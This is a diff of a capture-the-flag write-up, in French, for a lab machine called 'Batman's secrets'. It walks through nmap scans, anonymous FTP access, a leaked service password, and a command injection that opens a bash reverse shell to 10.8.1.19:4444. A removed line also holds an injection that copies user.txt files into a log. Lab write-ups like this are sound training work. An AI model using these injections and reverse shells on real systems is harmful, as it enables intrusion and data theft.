@@ -1,46 +1,62 @@
 # <Batman's secrets>
-
-## Techniques used
-Tout dabord j'ai effectué un nmap 
-```bash 
-nmap <adrr> -p- -sV
-```
-pour scanner les différents port ouvert, ensuite j'ai constaté qu'il y avait 3 port ouvert. Le port 21 déstiné à du transfert de fichier via connexion au server ftp et le port 22 pour de la connexion ssh et un port tcp.
-
-À ce moment là j'ai essayé de me connecté aux 3 serveurs avec des mots de passe par defaut comme admin password etc mais cela était en vin. J'ai ensuité cherché sur internet et vu que par defaut on peut se connecter à un serveur ftp en anonymes et ça à marché. J'ai ensuite observé que il y avait un fichier alert.py j'ai vu une possiblité de reverse shell qui ne marchait pas j'ai simpelement cat le fichier user.txt dans le report.txt
-
------ 
-
-## Tools used
-J'ai utilisé nmap pour le scan des port et ftp pour me connecter au serveur ftp enfin ssh.
-
------
-
-## Commands typed and their output
-<!-- Les commandes exécutées et leurs sorties exactes -->
-
-### Commande 1 : <Description brève>
+Demblée j'ai effectué un scan de la machine via nmap sur l'intégralité des ports de la machine.
 ```bash
-nmap <addr> -sV -p i-n
+nmap <addr> -p- --min-rate 1000 -T4
+Nmap scan report for 10.10.0.15
+Host is up (0.021s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT     STATE SERVICE
+22/tcp   open  ssh
+21/ftp   open vsftpd
+3000/tcp open 
 ```
-Cette commande permet de scanner les ports ouverts sur une machine d'interval i jusqu'à n.
-
-### Commande 2 : <Description brève>
+On observe qu'il y a 3 ports ouverts dont un fort ftp et un port tcp, j'ai donc décidé d'appronfondir le scan sur ces 2 ports
 ```bash
-ftp <addr> -p <port>
+nmap -p 3000,21 -sC -sV
+PORT     STATE SERVICE VERSION
+21/tcp   open  ftp     vsftpd 3.0.5
+| ftp-syst: 
+|   STAT: 
+| FTP server status:
+|      Connected to ::ffff:10.8.1.19
+|      Logged in as ftp
+|      TYPE: ASCII
+|      No session bandwidth limit
+|      Session timeout in seconds is 300
+|      Control connection is plain text
+|      Data connections will be plain text
+|      At session startup, client count was 4
+|      vsFTPd 3.0.5 - secure, fast, stable
+|_End of status
+| ftp-anon: Anonymous FTP login allowed (FTP code 230)
+| -rwxr-xr-x    1 0        0            1115 Jul 23 13:42 alert.py
+|_drwxrwxrwx    1 0        0            4096 Jul 23 13:42 logs [NSE: writeable]
+22/tcp   open  ssh     OpenSSH 10.0p2 Debian 7+deb13u4 (protocol 2.0)
+3000/tcp open  ppp?
+| fingerprint-strings: 
+|   DNSStatusRequestTCP, DNSVersionBindReqTCP, FourOhFourRequest, GenericLines, GetRequest, HTTPOptions, Help, RTSPRequest, X11Probe: 
+|     Gotham Hotline: Identify yourself.
+|     Unauthorized signal. Transmission terminated.
+|   Kerberos, NCP, NULL, RPCCheck, SMBProgNeg, SSLSessionReq, TLSSessionReq, TerminalServerCookie: 
+|_    Gotham Hotline: Identify yourself.
+1 service unrecognized despite returning data.
 ```
-Cette commande permet de se connecter au serveur ftp.
-
-### Commande 3 : <Description brève>
+Ensuite je décide de me connecté au serveur ftp et je constate qu'il y a un dossier log et un fichier alert.py je décide donc d'importer le fichier python.
+```bash
+ftp <addr>
+$> get alert.py
+```
+je constate que c'est un script serveur j'en deduis que c'est le serveur ouvert sur le port 3000 avec le mot de passe en clair et une possibilité je décide de me connecté via nc pour maintenir la connexion entre le serveur et ma machine pour éffectuer un reverse shell
 ```bash
 nc <addr> <port>
+🦇  Gotham Hotline: Identify yourself.
+$> G0th4mN33dsTh3B4t!
+Authorized signal. What is the emergency?
+$> ';bash -c "bash -i >& /dev/tcp/10.8.1.19/4444 0>&1" #
 ```
-Cette commande permet de se connecter au serveur tcp.
-
-
-### Commande 4 : <Injection>
 ```bash
-'; cat /home/*/user.txt /root/user.txt 2>/dev/null > /opt/hotline/logs/report.txt; #
-```
-Cette commande permet de chercher le fichier user.txt et de le rediriger dans le report.txt tout en ignorant les erreur
-
+bruce@gotham:~$ id
+uid=1000(bruce) gid=1000(bruce) groups=1000(bruce)
+bruce@gotham:~$ cd
+bruce@gotham:~$ cat user.txt 
+EPI{`flag`}
